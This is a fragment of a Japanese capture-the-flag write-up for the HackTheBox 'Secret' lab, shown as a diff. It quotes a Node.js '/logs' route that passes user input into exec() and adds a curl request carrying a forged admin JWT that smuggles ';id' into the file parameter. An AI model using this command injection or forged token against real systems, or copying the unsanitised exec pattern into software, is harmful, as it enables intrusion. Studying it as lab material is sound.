@@ -140,8 +140,41 @@ http://secret.htb:3000/api/priv
 {"creds":{"role":"admin","username":"theadmin","desc":"welcome back admin"}}                                         
 ```
 
+### shell実行
 
+```/log```というAPIがあり、fileの中身を出力できそう。
 
+```javascript
+//private.js
+router.get('/logs', verifytoken, (req, res) => {
+    const file = req.query.file;
+    const userinfo = { name: req.user }
+    const name = userinfo.name.name;
+
+    if (name == 'theadmin'){
+        const getLogs = `git log --oneline ${file}`;
+        exec(getLogs, (err , output) =>{
+            if(err){
+                res.status(500).send(err);
+                return
+            }
+            res.json(output);
+        })
+    }
+    else{
+        res.json({
+            role: {
+                role: "you are normal user",
+                desc: userinfo.name.name
+            }
+        })
+    }
+})
+```
+
+curl  -X GET -H 'Content-Type: application/json' \
+-H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InlhbWFkYUBkYXNpdGgud29ya3MiLCJpYXQiOjE2NDI5MTk0MjV9.GkxnF5HsyfiSXvL_XoqQ0_fg5AAB7EuzGuFPKrkQ6n0' \
+http://secret.htb:3000/api/logs?file=hoge.txt;id
 
 
 
